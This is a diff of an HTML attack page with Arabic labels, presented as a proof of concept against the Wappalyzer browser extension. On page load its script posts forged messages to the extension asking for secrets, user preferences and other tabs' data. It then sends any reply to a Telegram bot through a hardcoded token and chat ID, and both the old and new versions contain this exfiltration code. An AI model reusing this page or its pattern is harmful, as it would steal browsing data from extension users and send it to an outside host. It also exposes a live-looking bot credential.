@@ -1,53 +1,99 @@
 <!DOCTYPE html>
-<html>
+<html lang="ar" dir="rtl">
 <head>
-    <title>Advanced Security Research - PoC</title>
+    <meta charset="UTF-8">
+    <title>Security Research - High Impact PoC</title>
     <style>
-        body { background: #000; color: #0f0; font-family: 'Courier New', monospace; }
-        .critical { color: red; font-weight: bold; animation: blink 1s infinite; }
-        @keyframes blink { 0% { opacity: 1; } 50% { opacity: 0; } 100% { opacity: 1; } }
+        body { background: #0b0e14; color: #00ff41; font-family: 'Courier New', Courier, monospace; padding: 30px; line-height: 1.6; }
+        .container { max-width: 900px; margin: 0 auto; border: 2px solid #00ff41; box-shadow: 0 0 20px #00ff41; padding: 20px; border-radius: 10px; }
+        h1 { text-align: center; color: #fff; text-transform: uppercase; letter-spacing: 2px; border-bottom: 1px solid #00ff41; padding-bottom: 10px; }
+        .status-box { background: #1a1a1a; padding: 15px; border-radius: 5px; margin-bottom: 20px; font-size: 1.1em; }
+        .log-area { background: #000; height: 300px; overflow-y: scroll; padding: 15px; border: 1px dashed #00ff41; font-size: 0.9em; color: #33ff33; }
+        .critical { color: #ff3333; font-weight: bold; }
+        .success { color: #33ccff; }
     </style>
 </head>
 <body>
-    <h2>[!!!] Extention Data Leakage Lab [!!!]</h2>
-    <div id="output">جاري فحص صلاحيات الإضافة...</div>
 
-    <script>
-        const output = document.getElementById('output');
+<div class="container">
+    <h1>نظام اختراق قناة اتصال الإضافة</h1>
+    
+    <div class="status-box">
+        [+] الحالة: <span id="status">جاري بدء الهجوم...</span><br>
+        [+] المستهدف: Wappalyzer Extension<br>
+        [+] القناة: window.postMessage (Unvalidated Origin)
+    </div>
 
-        // دالة لإرسال البيانات للبوت بتاعك (للتجربة الشخصية فقط)
-        async function sendToTelegram(data) {
-            const token = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
-            const chatId = "468714664";
-            const text = encodeURIComponent("🚨 تم سحب بيانات من الإضافة:\n" + JSON.stringify(data, null, 2));
-            try {
-                await fetch(`https://api.telegram.org/bot${token}/sendMessage?chat_id=${chatId}&text=${text}`);
-            } catch(e) { console.error("Telegram error:", e); }
+    <div class="log-area" id="console">
+        [*] في انتظار استجابة الإضافة...
+    </div>
+</div>
+
+<script>
+    const logArea = document.getElementById('console');
+    const statusText = document.getElementById('status');
+    
+    // بيانات تليجرام الخاصة بك
+    const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
+    const TG_CHAT_ID = "468714664";
+
+    function updateLog(msg, type = '') {
+        const div = document.createElement('div');
+        div.className = type;
+        div.innerHTML = `> ${msg}`;
+        logArea.appendChild(div);
+        logArea.scrollTop = logArea.scrollHeight;
+    }
+
+    async function sendExfiltratedData(data) {
+        const text = encodeURIComponent("🚨 [HACKED] بيانات مسربة من الإضافة:\n" + JSON.stringify(data, null, 2));
+        try {
+            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${TG_CHAT_ID}&text=${text}`);
+            updateLog("تم تهريب البيانات بنجاح إلى تليجرام ✅", "success");
+        } catch (e) {
+            updateLog("فشل إرسال البيانات لتليجرام ❌", "critical");
         }
+    }
 
-        // محاولة سحب الـ Metadata والتقنيات (Information Disclosure)
-        function triggerLeak() {
-            const payloads = [
-                { action: "extract", data: "all_secrets" },
-                { action: "get_preferences", data: "*" },
-                { action: "analyze", url: window.location.href }
-            ];
-
-            payloads.forEach(p => {
-                window.postMessage({ wappalyzer: p }, "*");
-            });
+    // 1. الاستماع للردود المسربة من الإضافة
+    window.addEventListener("message", (event) => {
+        // فحص لو الرسالة جاية من Wappalyzer
+        if (event.data && (event.data.wappalyzer || event.data.action)) {
+            statusText.innerText = "تم اختراق قناة الاتصال!";
+            statusText.style.color = "#ff3333";
+            
+            const leakedData = event.data.wappalyzer || event.data;
+            updateLog("رصد استجابة مسربة من الإضافة!", "critical");
+            
+            // إرسال البيانات المسربة فوراً
+            sendExfiltratedData(leakedData);
         }
+    });
 
-        window.addEventListener("message", (event) => {
-            if (event.data && event.data.wappalyzer) {
-                output.innerHTML += `<p class="critical">> تم رصد رد مسرب: ${JSON.stringify(event.data.wappalyzer)}</p>`;
-                
-                // إرسال النتيجة لتليجرام عشان تشوفها على موبايلك
-                sendToTelegram(event.data.wappalyzer);
-            }
+    // 2. إطلاق "القذائف" (Payloads) لإجبار الإضافة على التسريب
+    function launchAttack() {
+        updateLog("بدء حقن الـ Payloads...");
+        
+        const attackVectors = [
+            // محاولة سحب بيانات التابة الحالية والتقنيات
+            { wappalyzer: { action: "extract", data: "force_full_leak", tabId: "all" } },
+            
+            // محاولة كسر الـ Context وسحب بيانات تابات أخرى (Facebook مثلاً)
+            { wappalyzer: { action: "analyze", url: "https://www.facebook.com", source: "external_exploit" } },
+            
+            // محاولة سحب إعدادات المستخدم (Preferences)
+            { wappalyzer: { action: "get_preferences" } }
+        ];
+
+        attackVectors.forEach(payload => {
+            window.postMessage(payload, "*");
         });
+    }
 
-        triggerLeak();
-    </script>
+    // انتظر ثانية واحدة لضمان تحميل الإضافة ثم اضرب
+    setTimeout(launchAttack, 2000);
+
+</script>
+
 </body>
 </html>
